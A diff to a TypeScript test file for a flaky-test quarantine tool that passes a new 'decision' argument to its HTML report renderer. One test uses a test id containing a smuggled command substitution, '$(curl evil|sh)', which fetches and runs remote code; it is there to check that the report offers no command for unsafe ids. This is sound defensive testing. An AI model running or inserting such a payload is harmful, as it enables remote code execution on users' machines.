@@ -1,3 +1,4 @@
+import { PASSED } from './fakes.js';
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { isTestId, parseQuarantine, quarantineReport, serializeQuarantine, shellArg, shouldPass, type QuarantineEntry } from '../src/quarantine.js';
@@ -170,7 +171,7 @@ test('html: a Quarantine section with since, reason, owner, trend, ready to rele
   const flipRuns = [...runs, ...runsOf(['unexpected'])];
   const scores = flakeScores(flipRuns);
   const report = quarantineReport(runs, entries(ID, 'p::gone.spec.ts::renamed'), scores);
-  const html = renderHtml({ latest: runs[runs.length - 1]!, runs, scores, clusters: [], passRates: [], quarantine: report });
+  const html = renderHtml({ decision: PASSED, latest: runs[runs.length - 1]!, runs, scores, clusters: [], passRates: [], quarantine: report });
   assert.match(html, /<h2>Quarantine<\/h2>/);
   assert.match(html, /2026-12-01/);
   assert.match(html, /float rounding, PAY-123/);
@@ -178,14 +179,14 @@ test('html: a Quarantine section with since, reason, owner, trend, ready to rele
   assert.match(html, /✓✓✓✓✓✓✓✓✓✓/);
   assert.match(html, /ready to release/);
   assert.match(html, /p::gone\.spec\.ts::renamed/);
-  assert.doesNotMatch(renderHtml({ latest: runs[0]!, runs, scores: [], clusters: [], passRates: [] }), /<h2>Quarantine<\/h2>/, 'no section without entries or suggestions');
+  assert.doesNotMatch(renderHtml({ decision: PASSED, latest: runs[0]!, runs, scores: [], clusters: [], passRates: [] }), /<h2>Quarantine<\/h2>/, 'no section without entries or suggestions');
 });
 
 test('html: a quarantined failure stays in the failed list, tagged; a suggestion with an unsafe id gets no command', () => {
   const unsafe = 'p::a.spec.ts::price $(curl evil|sh)';
   const runs = runsOf(['expected', 'unexpected']);
   const scores = flakeScores([...runsOf(['expected', 'unexpected', 'expected', 'unexpected', 'expected']).map((r) => ({ ...r, tests: r.tests.map((t) => (t.id === ID ? { ...t, id: unsafe } : t)) }))]);
-  const html = renderHtml({ latest: runs[1]!, runs, scores, clusters: [], passRates: [], quarantine: quarantineReport(runs, entries(ID), scores) });
+  const html = renderHtml({ decision: PASSED, latest: runs[1]!, runs, scores, clusters: [], passRates: [], quarantine: quarantineReport(runs, entries(ID), scores) });
   assert.match(html, /flaky one <b class="warn">quarantined<\/b>/);
   assert.doesNotMatch(html, /quarantine add .*curl/);
   assert.match(html, /quote the id for your shell/);
@@ -194,7 +195,7 @@ test('html: a quarantined failure stays in the failed list, tagged; a suggestion
 test('html: a suggested test shows the command that quarantines it', () => {
   const runs = runsOf(['expected', 'unexpected', 'expected', 'unexpected', 'expected']);
   const scores = flakeScores(runs);
-  const html = renderHtml({ latest: runs[runs.length - 1]!, runs, scores, clusters: [], passRates: [], quarantine: quarantineReport(runs, entries(), scores) });
+  const html = renderHtml({ decision: PASSED, latest: runs[runs.length - 1]!, runs, scores, clusters: [], passRates: [], quarantine: quarantineReport(runs, entries(), scores) });
   assert.match(html, /Suggested for quarantine/);
   assert.match(html, /pnpm exec playnium quarantine add &quot;p::a\.spec\.ts::flaky one&quot; --reason/);
 });
